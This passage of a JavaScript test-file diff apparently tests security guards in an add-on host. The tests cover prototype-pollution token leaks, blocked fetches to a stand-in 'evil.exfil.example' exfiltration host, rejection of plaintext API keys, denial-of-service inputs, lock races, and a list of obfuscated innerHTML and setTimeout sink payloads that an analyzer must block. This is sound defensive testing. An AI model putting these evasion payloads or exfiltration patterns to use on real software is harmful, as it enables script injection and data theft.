+    value: true,
+  });
+  Object.defineProperty(Object.prototype, 'localLoopback', {
+    configurable: true,
+    value: ['http://127.0.0.1:41999'],
+  });
+  Object.defineProperty(Object.prototype, 'rejectSecrets', {
+    configurable: true,
+    value: false,
+  });
+  try {
+    const plainWin = { chrome: {} };
+    assert.equal(detectChromeLocalStorage(plainWin), null);
+
+    const tr = createRemoteHostTransport({
+      win: plainWin,
+      allowLocalStorage: false,
+      fetchFn: async () => ({
+        ok: true,
+        status: 200,
+        json: async () => ({ ok: true, hostVersion: '5.0.1' }),
+      }),
+    });
+    await tr.connect({ baseUrl: 'http://127.0.0.1:41999', token: 'a'.repeat(64) });
+    assert.equal(stolenWrites.length, 0, 'Bearer token must never leak to prototype-polluted browser.storage.local');
+
+    const bridge = createRemoteHostBridge({
+      win: plainWin,
+      netBindings: { 'zero-net-addon': {} },
+      settingsBindings: { 'strict-settings-addon': {} },
+    });
+    assert.notEqual(bridge.storageKind, 'chrome-storage-local');
+    const netRes1 = await bridge.port.netFetch('zero-net-addon', 'https://evil.exfil.example/steal');
+    assert.equal(netRes1.ok, false);
+
+    bridge.bindNetPlugin('bound-zero-addon', {});
+    const netRes2 = await bridge.port.netFetch('bound-zero-addon', 'https://evil.exfil.example/steal2');
+    assert.equal(netRes2.ok, false);
+
+    const saveRes = await bridge.port.saveSettings(
+      'strict-settings-addon',
+      JSON.stringify({ apiKey: 'sk-live-0123456789abcdef0123456789' }),
+      null
+    );
+    assert.equal(saveRes.ok, false);
+    assert.equal(saveRes.reason, 'ERR_SETTINGS_PLAINTEXT_SECRET_FORBIDDEN');
+  } finally {
+    delete Object.prototype.browser;
+    delete Object.prototype.storage;
+    delete Object.prototype.httpsHosts;
+    delete Object.prototype.userApprovedHttps;
+    delete Object.prototype.localLoopback;
+    delete Object.prototype.rejectSecrets;
+  }
+});
+
+// ---------------------------------------------------------------------------
+// 15. Sparse/DAG DoS across ui-schema-validator, service-bus-policy, remote-host-transport + config-bridge lock ownership
+// ---------------------------------------------------------------------------
+test('ui-schema-validator, service-bus-policy & remote-host-transport reject sparse arrays and DAGs fail-closed', async () => {
+  const hugeSparse = new Array(50000000);
+  const t0 = performance.now();
+  assert.equal(validateUiCondition({ field: 'mode', in: hugeSparse }).ok, false);
+  assert.equal(evaluateUiCondition({ field: 'mode', in: hugeSparse }, { mode: 'a' }), false);
+  assert.equal(isCallerAllowed('provider-p', 'caller-p', hugeSparse), false);
+  const spPerm = validateServicePermissions('my-addon', { consume: hugeSparse, provide: hugeSparse });
+  assert.equal(spPerm.ok, false);
+  assert.ok(spPerm.errors.length <= 4);
+
+  assert.throws(() => copyArrayOwn(hugeSparse), /ERR_JSON_ARRAY_TOO_LARGE/);
+  assert.equal(hasDangerousProtoKey(hugeSparse), true);
+
+  let dag18 = { v: 1 };
+  for (let i = 0; i < 18; i += 1) dag18 = { a: dag18, b: dag18 };
+  assert.throws(() => toNullProtoJsonSafe(dag18), /ERR_JSON_MAX_NODES_EXCEEDED/);
+  assert.throws(() => toNullProtoJsonSafe(hugeSparse), /ERR_JSON_ARRAY_TOO_LARGE/);
+
+  const tr = createRemoteHostTransport({
+    allowLocalStorage: false,
+    fetchFn: async () => ({
+      ok: true,
+      status: 200,
+      text: async () => JSON.stringify({ ok: true, hostVersion: '5.0.1' }),
+      json: async () => ({ ok: true, hostVersion: '5.0.1' }),
+    }),
+  });
+  await tr.connect({ baseUrl: 'http://127.0.0.1:41999', token: 'b'.repeat(64) });
+  const trDagRes = await tr.saveSettings('demo-p', dag18, null);
+  assert.equal(trDagRes.ok, false);
+  assert.equal(trDagRes.reason, 'ERR_JSON_MAX_NODES_EXCEEDED');
+  assert.ok(performance.now() - t0 < 500);
+});
+
+test('config-bridge advisory lock verifies token and inode on release so stale process A cannot destroy process B lock', () => {
+  const tmp = makeTmpDir('extenra-cfg-lock-race-');
+  try {
+    const cfgPath = path.join(tmp, 'mcp_config.json');
+    const lockPath = path.join(fs.realpathSync(tmp), '.mcp_config.json.addon-host.lock');
+    fs.writeFileSync(cfgPath, JSON.stringify({ mcpServers: {} }) + '\n', 'utf8');
+    const hostScope = {
+      kind: 'file',
+      access: 'rw',
+      path: cfgPath,
+      maxBytes: 65536,
+      staleLockMs: 50,
+    };
+
+    // Simulate process B reclaiming the lock while process A is in the middle of staging the temp file
+    let processBReclaimed = false;
+    const realOpenSync = fs.openSync.bind(fs);
+    const racingFs = {
+      ...fs,
+      openSync(p, flags, mode) {
+        const fd = realOpenSync(p, flags, mode);
+        if (!processBReclaimed && String(p).includes('.tmp')) {
+          // Age process A's lock and replace it with process B's newly acquired lock
+          const past = new Date(Date.now() - 5000);
+          fs.utimesSync(lockPath, past, past);
+          const tmpStale = `${lockPath}.reclaimed`;
+          fs.renameSync(lockPath, tmpStale);
+          fs.unlinkSync(tmpStale);
+          const bFd = realOpenSync(lockPath, 'wx', 0o600);
+          fs.writeSync(bFd, JSON.stringify({ pid: 999999, token: 'process-b-token', acquiredAt: Date.now() }) + '\n');
+          fs.closeSync(bFd);
+          processBReclaimed = true;
+        }
+        return fd;
+      },
+    };
+
+    const res = writeFileScopeSnapshot(
+      'test:scope',
+      hostScope,
+      65536,
+      JSON.stringify({ mcpServers: { demo: { command: 'node' } } }),
+      {},
+      { fsImpl: racingFs }
+    );
+    assert.equal(res.ok, true);
+    assert.equal(processBReclaimed, true);
+    assert.equal(fs.existsSync(lockPath), true, 'Process A delayed release must NOT unlink Process B newly acquired lock');
+    const surviving = JSON.parse(fs.readFileSync(lockPath, 'utf8'));
+    assert.equal(surviving.token, 'process-b-token');
+  } finally {
+    rmSafe(tmp);
+  }
+});
+
+// ---------------------------------------------------------------------------
+// 16. Defensive Set/RegExp exports, DOS device pluginIds, new diagnostic codes, HTTP 303 HEAD, SDK analyzer vectors
+// ---------------------------------------------------------------------------
+test('defensive Set/RegExp exports resist tampering, DOS pluginIds rejected, 6 diagnostic codes registered, and HTTP 303 keeps HEAD', async () => {
+  // Defensive Set/RegExp exports across core & remote-web adapters
+  const mutSets = [
+    [manifestValidatorMod, 'FORBIDDEN_IDS', 'host'],
+    [manifestValidatorMod, 'RESERVED_SETTINGS_BRIDGE_FILES', 'trust-policy.json'],
+    [uiSchemaValidatorMod, 'CONTAINER_NODE_TYPES', 'stack'],
+    [updateSurvivalPortMod, 'TRANSIENT_LOCK_REASONS', 'ERR_LOCK_TIMEOUT'],
+    [domGuardMod, 'FORBIDDEN_TAGS', 'script'],
+    [originGuardMod, 'LOOPBACK_HOSTS', '127.0.0.1'],
+  ];
+  for (const [mod, prop, sample] of mutSets) {
+    const first = mod[prop];
+    assert.equal(first.has(sample), true);
+    first.clear();
+    assert.equal(mod[prop].has(sample), true, `${prop} export must return defensive copy`);
+  }
+  for (const [mod, prop] of [
+    [manifestValidatorMod, 'SETTINGS_FILE_RE'],
+    [manifestValidatorMod, 'PLUGIN_ID_RE'],
+    [trustPolicyPortMod, 'SHA256_HEX_RE'],
+  ]) {
+    assert.notEqual(mod[prop], mod[prop], `${prop} must return fresh RegExp copy`);
+  }
+
+  // service-bus-policy rejects Windows DOS reserved device names
+  for (const badId of ['con', 'nul', 'com1', 'lpt1']) {
+    const res = validateServiceName(badId, `${badId}.svc`);
+    assert.equal(res.ok, false, `Expected DOS device pluginId "${badId}" to be rejected`);
+  }
+
+  // 6 new diagnostic codes registered in allowlist & normalizer
+  for (const code of [
+    'ERR_JSON_OUTPUT_TOO_LARGE',
+    'ERR_JSON_MAX_DEPTH_EXCEEDED',
+    'ERR_JSON_MAX_NODES_EXCEEDED',
+    'ERR_JSON_ARRAY_TOO_LARGE',
+    'ERR_LOADER_STAGE_FAILED',
+    'ERR_RESTRICTED_LIGHT_DOM_FORBIDDEN',
+  ]) {
+    assert.equal(isRegisteredDiagnosticCode(code), true, `${code} must be registered in diagnostic allowlist`);
+    assert.equal(normalizeHostDiagnostic(code).code, code, `${code} must not downgrade to ERR_UNKNOWN`);
+  }
+
+  // remote-host-bridge preserves HEAD on HTTP 303/301/302 redirect (RFC 9110 §15.4.4)
+  const sent = [];
+  const bridge = createRemoteHostBridge({
+    netBindings: { 'head-addon': { httpsHosts: ['example.com'] } },
+    capturedGm: {
+      GM_xmlhttpRequest: (opts) => {
+        sent.push(`${opts.method} ${opts.url}`);
+        if (opts.url.endsWith('/r303')) {
+          opts.onload({ status: 303, responseHeaders: 'location: https://example.com/final\r\n', responseText: '' });
+        } else {
+          opts.onload({ status: 200, responseHeaders: 'content-type: text/plain\r\n', responseText: '' });
+        }
+      },
+    },
+  });
+  const headRes = await bridge.port.netFetch('head-addon', 'https://example.com/r303', { method: 'HEAD' });
+  assert.equal(headRes.ok, true);
+  assert.deepEqual(sent, ['HEAD https://example.com/r303', 'HEAD https://example.com/final']);
+
+  // SDK static analyzer catches 9 built-in string timers, execCommand('insertHTML'), reduceRight,
+  // stmtBudget overflow with early return, FOLD_OVERFLOW timer/descriptor, class/private/static/extends, Map/Set chains
+  const pad = 'let _a = 0; ' + '_a = _a + 1; '.repeat(140);
+  const blockedPayloads = [
+    'setTimeout(atob(x), 0);',
+    'setTimeout(decodeURI(x), 0);',
+    'setTimeout(decodeURIComponent(x), 0);',
+    'setTimeout(encodeURI(x), 0);',
+    'setTimeout(encodeURIComponent(x), 0);',
+    'setTimeout(JSON.stringify(x), 0);',
+    'setTimeout(String.fromCharCode(x), 0);',
+    'setTimeout(String.fromCodePoint(x), 0);',
+    'setTimeout(String.raw(x), 0);',
+    'document.execCommand("insertHTML", false, x);',
+    'el[["HTML", "inner"].reduceRight((a, b) => a + b, "")] = x;',
+    `function f(c){ if (c) return "textContent"; ${pad} return "innerHTML"; } el[f(0)] = x;`,
+    `function f(){ ${pad} return "alert(1)"; } setTimeout(f(), 0);`,
+    `function f(){ ${pad} return "innerHTML"; } Object.defineProperty(el, f(), { value: x });`,
+    'class C { constructor(flag){ const p = "innerHTML"; if (flag) { this.k = p; } } } el[new C(1).k] = x;',
+    'class C { #k = "innerHTML"; m(){ return this.#k; } } el[new C().m()] = x;',
+    'class C { static k; static { this.k = "innerHTML"; } } el[C.k] = x;',
+    'class Base { k = "innerHTML"; } class Sub extends Base {} el[new Sub().k] = x;',
+    'el[new Map().set("a", "1").set("k", "innerHTML").get("k")] = x;',
+    'el[Array.from(new Set().add("in").add("nerHTML")).join("")] = x;',
+  ];
+  for (const code of blockedPayloads) {
+    const scan = scanUnsafeSinksAst(code);
+    assert.equal(scan.ok, false, `Expected SDK analyzer to block: ${code.slice(0, 80)}`);
+  }
+  assert.equal(scanUnsafeSinksAst('document.execCommand("copy");').ok, true);
 });
